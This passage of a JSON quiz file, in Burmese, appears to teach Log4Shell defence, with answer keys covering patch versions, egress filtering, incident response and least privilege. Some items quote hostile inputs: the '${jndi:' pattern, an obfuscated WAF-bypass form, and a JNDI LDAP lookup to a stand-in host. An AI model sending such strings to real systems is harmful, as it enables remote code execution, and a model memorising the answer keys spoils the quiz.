+   "explain": "2.15.0 fix က Thread Context lookup သုံးတဲ့ configuration မှာ မပြည့်စုံခဲ့ဘူး။ 2.16.0 က message lookup ကို ဖယ်ရှားပြီး JNDI ကို default ပိတ်ခဲ့တယ်။ ပထမ patch က နောက်ဆုံး မဟုတ်နိုင်ဘူး။"
+  },
+  {
+   "id": "q7",
+   "type": "mcq",
+   "topic": "Final fix version",
+   "question": "December 2021 CVE လေးခုလုံးကို ပိတ်တဲ့ version က (Java 8+)?",
+   "options": [
+    "2.15.0",
+    "2.17.1",
+    "2.16.0",
+    "2.14.1"
+   ],
+   "answer": 1,
+   "explain": "2.17.1 က CVE-2021-44228, 45046, 45105, 44832 လေးခုလုံးကို ပိတ်တယ်။ 2.15.0 နဲ့ 2.16.0 က အဆင့်ဆင့် fix တွေပဲ ဖြစ်ပြီး နောက်ပိုင်း CVE တွေ ကျန်နေသေးတယ်။"
+  },
+  {
+   "id": "q8",
+   "type": "mcq",
+   "topic": "Transitive dependency",
+   "question": "Team အများကြီးက Log4j ပါနေမှန်း မသိခဲ့ရတဲ့ အကြောင်းက?",
+   "options": [
+    "ကိုယ်တိုက် တိုက်ရိုက် မသုံးဘဲ framework/vendor product ထဲမှာ transitive dependency အဖြစ် ပါနေလို့",
+    "Log4j က အသစ်မို့",
+    "Documentation မရှိလို့",
+    "Log4j က လျှို့ဝှက်ထားလို့"
+   ],
+   "answer": 0,
+   "explain": "Dependency tree နက်ရင် library တစ်ခုက ဘယ်နေရာက ဝင်လာမှန်း မသိနိုင်ဘူး။ ဒါကြောင့် SBOM (dependency စာရင်း) က အရေးကြီးတာ။"
+  },
+  {
+   "id": "q9",
+   "type": "mcq",
+   "topic": "Defense in depth",
+   "question": "Egress filtering (outbound connection ပိတ်တာ) က Log4Shell ကို ဘယ်လို ကူညီသလဲ?",
+   "options": [
+    "User login ကို ကာကွယ်တယ်",
+    "Patch bypass ဖြစ်ရင်တောင် app server က attacker ရဲ့ LDAP server ကို ဆက်သွယ်လို့ မရအောင် ကာကွယ်တဲ့ နောက်အလွှာ ဖြစ်တယ်",
+    "Patch အစား အပြည့်အဝ ကာကွယ်တယ်",
+    "Log ကို မြန်စေတယ်"
+   ],
+   "answer": 1,
+   "explain": "အလွှာတစ်ခုချင်းက မပြည့်စုံပေမယ့် ပေါင်းလိုက်ရင် attacker က အားလုံးကို ကျော်ရမယ်။ Egress filtering က patch ရဲ့ အစားထိုး မဟုတ်ဘူး၊ အပို အလွှာပဲ။"
+  },
+  {
+   "id": "q10",
+   "type": "mcq",
+   "topic": "WAF limitation",
+   "question": "WAF မှာ ${jndi: pattern block လုပ်ရုံနဲ့ ဘာကြောင့် မလုံလောက်တာလဲ?",
+   "options": [
+    "WAF က နှေးလို့",
+    "WAF က HTTPS မဖတ်နိုင်လို့",
+    "Pattern က ရှည်လွန်းလို့",
+    "Obfuscated ပုံစံတွေ (${${lower:j}ndi:...} လို) နဲ့ pattern ကို ကျော်လို့ရလို့"
+   ],
+   "answer": 3,
+   "explain": "Lookup substitution က nested ဖြစ်နိုင်လို့ payload ကို ပုံစံအမျိုးမျိုး ဖုံးကွယ်လို့ရတယ်။ Pattern matching က အပို အလွှာအနေနဲ့ ကောင်းပေမယ့် patch ရဲ့ အစားထိုး မဟုတ်ဘူး။"
+  },
+  {
+   "id": "q11",
+   "type": "mcq",
+   "topic": "Post-patch detection",
+   "question": "Patch လုပ်ပြီးရင် ဘာကြောင့် detection ဆက်လုပ်ရတာလဲ?",
+   "options": [
+    "Patch မလုပ်ခင် ဝင်ခံရပြီးသားဆိုရင် attacker/backdoor က ကျန်နေနိုင်လို့",
+    "Log ကြည့်ရတာ ပျော်လို့",
+    "Compliance အတွက် သက်သက်",
+    "Patch က အလုပ်မဖြစ်လို့"
+   ],
+   "answer": 0,
+   "explain": "Patch က အပေါက်ကို ပိတ်ရုံပဲ၊ အရင်က ဝင်ထားသူကို မထုတ်ပစ်ဘူး။ Log ထဲမှာ ${jndi: pattern၊ မမျှော်လင့်တဲ့ outbound connection တွေ ရှာရမယ်။"
+  },
+  {
+   "id": "q12",
+   "type": "mcq",
+   "topic": "Data vs code",
+   "question": "Log4Shell၊ SQL injection၊ XSS တို့ရဲ့ ဘုံအရင်းအမြစ်က?",
+   "options": [
+    "Encryption မရှိတာ",
+    "Password အားနည်းတာ",
+    "Untrusted data ကို interpreter က code/instruction အဖြစ် အဓိပ္ပာယ်ကောက်ယူတာ",
+    "Server နှေးတာ"
+   ],
+   "answer": 2,
+   "explain": "သုံးခုလုံးက data/code နယ်နိမိတ် ပျက်တာပဲ။ Log message က data ဖြစ်သင့်ပေမယ့် lookup က instruction အဖြစ် လုပ်ဆောင်တယ်။ Principle က အတူတူ၊ ပုံစံပဲ ကွာတယ်။"
+  },
+  {
+   "id": "q13",
+   "type": "tf",
+   "topic": "True/false: small sites are safe",
+   "question": "Site သေးသေးလေးဆိုရင် attacker တွေ စိတ်မဝင်စားလို့ patch မြန်မြန် လုပ်စရာ မလိုဘူး။",
+   "options": [
+    "True",
+    "False"
+   ],
+   "answer": 1,
+   "explain": "မမှန်ဘူး။ Scanning က automated ဖြစ်ပြီး IP range တစ်ခုလုံးကို စက်က စစ်တယ်။ Site အရွယ်က ကာကွယ်မှု မဟုတ်ဘူး — internet-facing ဆိုရင် နာရီပိုင်းအတွင်း scan ခံရမယ်။"
+  },
+  {
+   "id": "q14",
+   "type": "mcq",
+   "topic": "Least privilege feature",
+   "question": "JNDI lookup feature က least-privilege principle ကို ဘယ်လို ချိုးဖောက်သလဲ?",
+   "options": [
+    "User အများကြီး သုံးလို့",
+    "Feature က အသစ်မို့",
+    "Logging library တစ်ခုအတွက် log message ကနေ network connection ဖွင့်ပြီး remote code load လုပ်နိုင်တဲ့ အစွမ်းက လိုအပ်တာထက် အလွန်အကျွံ ဖြစ်နေလို့",
+    "Documentation မရှိလို့"
+   ],
+   "answer": 2,
+   "explain": "Least-privilege က account အတွက်တင် မဟုတ်ဘူး၊ feature အတွက်လည်း မှန်တယ်။ Log ရေးတဲ့ အလုပ်အတွက် remote code loading အစွမ်း မလိုဘူး။"
+  },
+  {
+   "id": "q15",
+   "type": "mcq",
+   "topic": "Inventory value",
+   "question": "SBOM/dependency စာရင်း ကြိုရှိတဲ့ team က ဘာအကျိုး ရသလဲ?",
+   "options": [
+    "\"ငါတို့ ထိလား\" ဆိုတဲ့ မေးခွန်းကို နာရီပိုင်းအတွင်း ဖြေပြီး patch ကို ဦးစားပေး လုပ်နိုင်တယ်",
+    "Code ပိုမြန်တယ်",
+    "User ပိုများလာတယ်",
+    "Server bill သက်သာတယ်"
+   ],
+   "answer": 0,
+   "explain": "Disclosure ကနေ mass scanning အထိ နာရီပိုင်းပဲ ကြာတယ်။ Inventory ရှာဖို့ ရက်ကြာရင် အဲဒီ ရက်တွေလုံး ဖွင့်ထားသလို ဖြစ်နေမယ်။"
+  },
+  {
+   "id": "q16",
+   "type": "mcq",
+   "topic": "Workaround limits",
+   "question": "LOG4J_FORMAT_MSG_NO_LOOKUPS=true workaround ရဲ့ ကန့်သတ်ချက်က?",
+   "options": [
+    "Patch ထက် ကောင်းတယ်",
+    "လုံးဝ အလုပ်မဖြစ်ဘူး",
+    "Server restart မလိုဘူး",
+    "Version 2.10+ မှာပဲ အလုပ်ဖြစ်ပြီး configuration အလိုက် ကာကွယ်မှု မပြည့်စုံနိုင်ဘူး — အချိန်ဝယ်ပေးရုံပဲ"
+   ],
+   "answer": 3,
+   "explain": "Workaround တွေက version နဲ့ configuration အပေါ် မူတည်တယ်။ Upgrade မလုပ်နိုင်သေးချိန်မှာ အချိန်ဝယ်ဖို့ ကောင်းပေမယ့် ထာဝရ အဖြေ မဟုတ်ဘူး။"
+  },
+  {
+   "id": "q17",
+   "type": "mcq",
+   "topic": "Incident response order",
+   "question": "ဝင်ခံရပြီလို့ သံသယ ရှိရင် မှန်တဲ့ အစဉ်က?",
+   "options": [
+    "ချက်ချင်း server ဖျက်ပစ်",
+    "Contain → preserve (log/snapshot သိမ်း) → rebuild → credential rotate → notify",
+    "User တွေကို အရင် အသိပေး၊ ပြီးမှ စစ်",
+    "Patch လုပ်ပြီး မေ့ပစ်"
+   ],
+   "answer": 1,
+   "explain": "Week 51 response plan အစဉ်ပဲ။ အရင် ထိန်းချုပ်၊ သက်သေ သိမ်း၊ သန့်ရှင်းတဲ့ စနစ် ပြန်ဆောက်၊ credential အကုန် လဲ၊ ပြီးမှ အသိပေး။ ချက်ချင်း ဖျက်ပစ်ရင် သက်သေ ပျောက်ပြီး ဘယ်လောက် ထိခိုက်လဲ မသိနိုင်ဘူး။"
+  },
+  {
+   "id": "q18",
+   "type": "tf",
+   "topic": "True/false: patch removes attacker",
+   "question": "Patch တင်လိုက်ရင် အရင်က ဝင်ထားတဲ့ attacker လည်း ထွက်သွားမယ်။",
+   "options": [
+    "True",
+    "False"
+   ],
+   "answer": 1,
+   "explain": "မမှန်ဘူး။ Patch က ဝင်ပေါက်ကို ပိတ်ရုံပဲ။ Backdoor၊ ခိုးထားတဲ့ credential တွေက ကျန်နေနိုင်တယ် — detection၊ rebuild၊ rotate လိုတယ်။"
+  },
+  {
+   "id": "q19",
+   "type": "mcq",
+   "topic": "Dependency as code",
+   "question": "\"Dependency က ကိုယ့် code ပဲ\" ဆိုတာ ဘာကို ဆိုလိုတာလဲ?",
+   "options": [
+    "License က ကိုယ့်ဟာ ဖြစ်လို့",
+    "Update လုပ်စရာ မလိုလို့",
+    "ကိုယ်ရေးထားတာမို့",
+    "ကိုယ်မရေးထားပေမယ့် ကိုယ့် server ပေါ်မှာ ကိုယ့် permission နဲ့ run နေလို့ attack surface ဖြစ်တယ်"
+   ],
+   "answer": 3,
+   "explain": "Library တစ်ခုရဲ့ vulnerability က ကိုယ့်စနစ်ရဲ့ vulnerability ပဲ ဖြစ်သွားတယ်။ စာရင်းထား၊ scan လုပ်၊ မလိုတာဖယ်၊ မြန်မြန် patch လုပ်ရမယ်။"
+  },
+  {
+   "id": "q20",
+   "type": "mcq",
+   "topic": "Patch speed",
+   "question": "Harry ရဲ့ အယူအဆအရ version bump အသေးလေးတွေကို ဘယ်လို သဘောထားသင့်လဲ?",
+   "options": [
+    "Major version ပဲ အရေးကြီးတယ်",
+    "လျစ်လျူရှုထားလို့ ရတယ်",
+    "Last-digit bump တွေက security hotfix ဖြစ်တတ်လို့ မြန်မြန် တင်သင့်တယ်၊ dependency ကို ပုံမှန် ပြန် scan လုပ်ရမယ်",
+    "နှစ်တစ်ခါပဲ update လုပ်သင့်တယ်"
+   ],
+   "answer": 2,
+   "explain": "မနေ့က clean ဖြစ်တဲ့ code က ဒီနေ့ CVE အသစ်ကြောင့် unsafe ဖြစ်သွားနိုင်တယ်။ Patch ကို ပုံမှန်၊ မြန်မြန် တင်တဲ့ အလေ့အထက security ရဲ့ အခြေခံပဲ။"
+  },
+  {
+   "id": "q21",
+   "type": "mcq",
+   "topic": "Prioritization",
+   "question": "Patch လုပ်တဲ့အခါ ဘယ်စနစ်ကို အရင် ဦးစားပေးသင့်လဲ?",
+   "options": [
+    "အတွင်းပိုင်း test server",
+    "Internet-facing စနစ်တွေ — attacker က တိုက်ရိုက် ရောက်နိုင်တဲ့ နေရာတွေ",
+    "အကြီးဆုံး server",
+    "အဟောင်းဆုံး server"
+   ],
+   "answer": 1,
+   "explain": "Attacker က အရင် ရောက်နိုင်တဲ့ နေရာကို အရင် ပိတ်ရမယ်။ Internet-facing က နာရီပိုင်းအတွင်း scan ခံရမှာ၊ internal က နောက်မှ လုပ်လို့ရတယ် (ဒါပေမယ့် လုပ်ရမယ်)။"
+  },
+  {
+   "id": "q22",
+   "type": "mcq",
+   "topic": "Log4j 1.x",
+   "question": "Log4j 1.x က ဒီ CVE မှာ ဘာကြောင့် မထိတာလဲ?",
+   "options": [
+    "1.x မှာ message lookup feature မရှိလို့",
+    "1.x က Java မဟုတ်လို့",
+    "1.x ကို ဘယ်သူမှ မသုံးလို့",
+    "1.x က ပိုလုံခြုံအောင် ရေးထားလို့"
+   ],
+   "answer": 0,
+   "explain": "Vulnerability က lookup substitution feature မှာပဲ ရှိတာ။ 1.x မှာ အဲဒီ feature မရှိဘူး။ Feature နည်းတာက တစ်ခါတလေ attack surface နည်းတာ ဖြစ်တယ်။"
+  },
+  {
+   "id": "q23",
+   "type": "mcq",
+   "topic": "Your VPS audit",
+   "question": "William ရဲ့ Singapore VPS အတွက် Log4Shell သင်ခန်းစာကနေ လက်တွေ့ လုပ်စရာက?",
+   "options": [
+    "Firewall ပိတ်တာ",
+    "Run နေတဲ့ software/version စာရင်း ထားပြီး security update ကို ပုံမှန် စစ်/တင်၊ လိုတဲ့ port ပဲ ဖွင့်၊ log ကြည့်တဲ့ အလေ့အထ လုပ်တာ",
+    "Java install လုပ်တာ",
+    "Server ပိတ်ပစ်တာ"
+   ],
+   "answer": 1,
+   "explain": "ကိုယ့်စနစ်မှာ Java မရှိရင်တောင် panel/Xray/subscription service ရဲ့ vulnerability က အလားတူ ရောက်လာနိုင်တယ်။ Inventory + မြန်မြန် patch + least-privilege + log ကြည့်တာက ကာကွယ်မှုပဲ။"
+  },
+  {
+   "id": "q24",
+   "type": "mcq",
+   "topic": "Diagnosis",
+   "question": "Server log ထဲမှာ ${jndi:ldap://unknown.example/x} ဆိုတဲ့ စာကြောင်း တွေ့ရင် ပထမဆုံး ဘာလုပ်သင့်လဲ?",
+   "options": [
+    "Log ကို ဖျက်ပစ်",
+    "Server ကို ချက်ချင်း ပိတ်ပစ် (ဘာမှ မစစ်ဘဲ)",
+    "လျစ်လျူရှုထား — scanner တွေက ပုံမှန်ပဲ",
+    "တိုက်ခိုက်မှု ကြိုးစားချက် ဖြစ်နိုင်လို့ log ကို သိမ်းထား၊ စနစ်က ထိခိုက်တဲ့ version လား စစ်၊ outbound connection ဖြစ်ခဲ့လား စစ်၊ patch/mitigate လုပ်ပါ"
+   ],
+   "answer": 3,
+   "explain": "ဒါက exploitation ကြိုးစားချက်ရဲ့ သက်သေပဲ။ သက်သေ သိမ်း၊ ထိခိုက်မှု စစ်၊ patch လုပ်။ Log ဖျက်တာက သက်သေ ဖျက်တာ၊ လျစ်လျူရှုတာက အောင်မြင်သွားတဲ့ တိုက်ခိုက်မှုကို လွတ်သွားစေနိုင်တယ်။"
+  }
+ ],
+ "openQuestions": [
+  {
+   "id": "o1",
+   "question": "William ရဲ့ Safe Route VPN စနစ် (Singapore VPS၊ panel၊ subscription service၊ Cloudflare Workers) အတွက် dependency/software inventory စာရင်း ဘယ်လို ဆောက်မလဲ၊ vulnerability တစ်ခု ထွက်လာရင် ဘယ်လောက် မြန်မြန် patch လုပ်နိုင်မလဲ ဆိုတာ plan ရေးပြပါ။",
+   "prompt": "Case Week 51 Q1: Dependency inventory and patch plan for Safe Route VPN — I will answer in chat, please grade with explanation."
+  },
+  {
+   "id": "o2",
+   "question": "Defense-in-depth ကို ကိုယ့်စကားနဲ့ ရှင်းပြပြီး Log4Shell မှာ အလွှာ သုံးခု (patch၊ egress filtering၊ least-privilege) က တစ်ခုချင်း ဘယ်လို ကာကွယ်ပေးလဲ၊ တစ်ခုပဲ ရှိရင် ဘာဖြစ်မလဲ ဆိုတာ ဥပမာနဲ့ ပြပါ။",
+   "prompt": "Case Week 51 Q2: Defense in depth explained with Log4Shell layers — I will answer in chat, please grade with explanation."
+  },
+  {
+   "id": "o3",
+   "question": "School system ရဲ့ n8n workflow တစ်ခုမှာ credential အများကြီး ပါနေပြီး ဘယ်သူတွေ access ရလဲ မရှင်းဘူးဆိုရင် least-privilege audit ကို ဘယ်လို လုပ်မလဲ၊ ဘာတွေ စစ်ပြီး ဘာတွေ ပြင်မလဲ အစဉ်လိုက် ရေးပြပါ။",
+   "prompt": "Case Week 51 Q3: Least-privilege audit for school automation — I will answer in chat, please grade with explanation."
+  }
+ ]
+}
